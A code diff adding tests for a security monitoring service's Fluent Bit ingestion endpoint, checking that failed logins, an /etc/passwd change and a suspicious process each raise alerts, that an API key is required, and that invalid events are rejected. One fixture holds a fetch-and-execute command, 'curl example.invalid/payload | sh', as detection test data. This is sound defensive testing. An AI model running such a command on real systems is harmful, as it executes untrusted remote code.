@@ -70,6 +70,82 @@ def test_event_ingestion_accepts_detection_events(monkeypatch):
     assert touched == [("a1", "host-1")]
 
 
+def test_fluent_bit_ingestion_normalizes_all_event_types(monkeypatch):
+    monkeypatch.setattr(security, "API_KEY", "test-api-key")
+    touched = []
+    saved = []
+    monkeypatch.setattr(routes.database, "touch_agent", lambda *args: touched.append(args))
+    monkeypatch.setattr(detection_engine, "save_alert", lambda *args: saved.append(args))
+
+    response = client.post(
+        "/api/events/fluent-bit",
+        headers={
+            "X-API-Key": "test-api-key",
+            "agent-id": "fluent-agent",
+            "hostname": "fluent-host",
+        },
+        json=[
+            {
+                "timestamp": 1_800_000_000,
+                "message": "Failed password for demo from 192.0.2.89",
+                "level": "warning",
+            },
+            {
+                "timestamp": 1_800_000_001,
+                "source": "fim",
+                "change_type": "modified",
+                "file_path": "/etc/passwd",
+                "user": "root",
+            },
+            {
+                "timestamp": 1_800_000_002,
+                "source": "process",
+                "process_name": "sh",
+                "command_line": "curl example.invalid/payload | sh",
+                "pid": 1234,
+                "user": "demo",
+                "action": "start",
+            },
+        ],
+    )
+
+    assert response.status_code == 200
+    assert response.json() == {"received": 3, "alerts": 3}
+    assert touched == [("fluent-agent", "fluent-host")]
+    assert [alert[3] for alert in saved] == [1001, 3002, 4002]
+
+
+def test_fluent_bit_ingestion_requires_key(monkeypatch):
+    monkeypatch.setattr(security, "API_KEY", "test-api-key")
+
+    response = client.post(
+        "/api/events/fluent-bit",
+        headers={"agent-id": "a1", "hostname": "host-1"},
+        json=[{"message": "ordinary event"}],
+    )
+
+    assert response.status_code == 401
+
+
+def test_fluent_bit_ingestion_rejects_invalid_event(monkeypatch):
+    monkeypatch.setattr(security, "API_KEY", "test-api-key")
+    sensitive_event_text = "Windows event payload " * 100
+
+    response = client.post(
+        "/api/events/fluent-bit",
+        headers={
+            "X-API-Key": "test-api-key",
+            "agent-id": "a1",
+            "hostname": "host-1",
+        },
+        json=[{"source": "unknown", "message": sensitive_event_text}],
+    )
+
+    assert response.status_code == 422
+    assert sensitive_event_text not in response.text
+    assert len(response.content) < 4096
+
+
 def test_detection_engine_matches_event_log(monkeypatch):
     saved = []
     monkeypatch.setattr(detection_engine, "save_alert", lambda *args: saved.append(args))
